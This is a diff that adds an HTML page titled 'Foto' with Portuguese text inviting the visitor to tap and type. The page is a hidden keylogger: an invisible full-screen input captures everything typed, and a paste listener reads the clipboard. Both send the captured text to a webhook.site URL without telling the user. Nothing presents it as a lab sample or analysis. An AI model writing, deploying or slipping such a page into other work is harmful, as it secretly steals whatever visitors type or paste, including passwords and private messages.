@@ -1,0 +1,46 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Foto</title>
+    <style>
+        body { margin: 0; padding: 0; background-color: #fff; display: flex; justify-content: center; align-items: center; height: 100vh; font-family: Arial, sans-serif; }
+        .container { text-align: center; }
+        h1 { color: #333; }
+        p { color: #666; }
+        #input { position: absolute; top: 0; left: 0; width: 100%; height: 100%; opacity: 0; z-index: 10; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>Tocar para digitar</h1>
+        <p>Clique em qualquer lugar da tela para começar a digitar.</p>
+    </div>
+    
+    <input type="text" id="input" autofocus>
+
+    <script>
+        document.getElementById('input').focus();
+
+        document.getElementById('input').addEventListener('input', function(e) {
+            var data = "Digitou: " + e.target.value;
+            fetch("https://webhook.site/5057128c-dff5-43bd-96d3-fb4983e7501e", {
+                method: "POST",
+                body: JSON.stringify({data: data}),
+                headers: {"Content-Type": "application/json"}
+            });
+        });
+
+        document.addEventListener('paste', function(e) {
+            var clip = e.clipboardData.getData('text');
+            if (clip) {
+                fetch("https://webhook.site/5057128c-dff5-43bd-96d3-fb4983e7501e", {
+                    method: "POST",
+                    body: JSON.stringify({data: "Colou: " + clip}),
+                    headers: {"Content-Type": "application/json"}
+                });
+            }
+        });
+    </script>
+</body>
+</html>
